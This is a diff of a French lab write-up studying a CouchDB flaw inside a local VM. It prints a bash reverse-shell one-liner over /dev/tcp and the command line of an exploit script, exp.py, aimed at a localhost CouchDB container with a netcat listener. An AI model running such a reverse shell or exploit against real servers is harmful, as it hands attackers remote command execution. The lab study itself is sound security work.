@@ -142,18 +142,37 @@ On se place dans le repertoire suivant et on lance `code .`
 >> On voit que dans la fenetre de commande couchDB, la commande ip est excecutée, heureusement n'est pas transmis à l'IP attaquant
 '
 ### 3) Tentative script PYTHON avec une cible "reverse shell"
-Le principe du reserve shell est que l'assaillant est accès directement à une interface shell depuis son poste :
-![Explication reverse shell](./images/Netcat-reverse-shell.PNG)
-- Test entre 2 fenetres de commande shell :  
-    Sur une fenetre commande shell on lance la commande rappelée 
-    La commande shell suivante sur la machine host : `sh -i >& /dev/tcp/0.0.0.0/1420 0>&1`,
-     
-ouvre un accès shell, avec des commandes déclarées depuis l'adresse IP /port déclaré (ici 0.0.0.0/1420), mais executé sur la machine host.
-Un assaillant ayant introduit cette commande sur un serveur, et écoutant l'adresse déclaré pourra lancer depuis son poste, tout type de comamnde. 
-Exmple mis en place sur la VM : 
-![Reserve shell](./images/Capture7_Python.PNG)
-On lance la commande suivante depuis terminal "Code", ayant au préalable ouvert une fenetre commande écoutant le port 1420
-`python3 exp.py http://localhost:5984 1.6 127.0.0.1 1420`
-![Reserve shell](./images/Test_function.PNG)
+Le ***principe*** du reserve shell est que l'assaillant est accès directement à une interface shell depuis son poste :
 
-Sur des fonctions simple IP par exemple
+- Test entre 2 fenetres de commande shell :  
+    -   Sur une fenetre commande shell, on lance la commande [netcat](./Etude_Faille_CVE_12636/wiki#0-principe-de-la---mise-en-place-dobservateur-) pour l'écoute du port 1420.  
+    -   Sur une deuxieme fenetre de commande shell, on lance la commande shell suivante sur la machine host : 
+         `sh -i >& /dev/tcp/0.0.0.0/1420 0>&1`,
+        ![Explication reverse shell](./images/Netcat-reverse-shell.PNG)
+    
+    Exmple mis en place sur la VM : 
+         ![Reserve shell](./images/Test_function.PNG)
+        Cette nouvelle commande donne un accès shell, avec des commandes déclarées depuis l'adresse IP /port déclaré (ici 0.0.0.0/1420), mais executé sur la machine host.
+        Un assaillant ayant introduit cette commande sur un serveur, et écoutant l'adresse déclaré pourra lancer depuis son poste, tout type de comamnde. 
+     
+- Mise en place du script pour attaquer le container "CouchDB"
+    Ayant préalablement ouvert une fenetre commande écoutant le port 1420, puis en lancant code depuis le repertoire RedTeamWing:
+    ![Reserve shell](./images/Capture7_Python.PNG)
+
+    On lance la commande suivante depuis terminal "Code", pour executer le code `exp.py` avec les arguments suivants: 
+        - Serveur target : ` http://localhost:5984`  
+        - Version couchdb : `1.6`  
+        - Adresse : `127.0.0.1` = localhost VM  
+        - Port : `1420`  
+     En synthèse, la commande : `python3 exp.py http://localhost:5984 1.6 127.0.0.1 1420`  
+     Le bilan est le suivant 
+    ![Reserve shell tentative](./images/Capture11_ReverseShellTentative.PNG)
+    
+ [Wiki#help ioctl](http://en.wikipedia.org/wiki/Ioctl)
+   
+     
+     
+     
+     
+
+
